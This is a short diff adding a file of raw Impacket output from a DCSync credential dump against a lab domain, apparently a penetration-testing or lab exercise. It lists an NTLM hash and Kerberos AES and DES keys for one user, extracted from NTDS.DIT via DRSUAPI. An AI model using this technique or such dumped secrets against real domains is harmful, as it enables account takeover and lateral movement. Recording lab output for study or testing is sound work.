@@ -1,0 +1,10 @@
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+projectlab.aj.local\maya:1112:aad3b435b51404eeaad3b435b51404ee:91a317a6256908924c8f1e2514cb7ede:::
+[*] Kerberos keys grabbed
+projectlab.aj.local\maya:aes256-cts-hmac-sha1-96:d1a84eae1d9c39aa48a4146d6532eff575a0daf1d47c04dd06792620a80a93bf
+projectlab.aj.local\maya:aes128-cts-hmac-sha1-96:fcc408e94a55de0d874b2e7c333e5d8a
+projectlab.aj.local\maya:des-cbc-md5:7fbf8f5b37528aab
+[*] Cleaning up... 
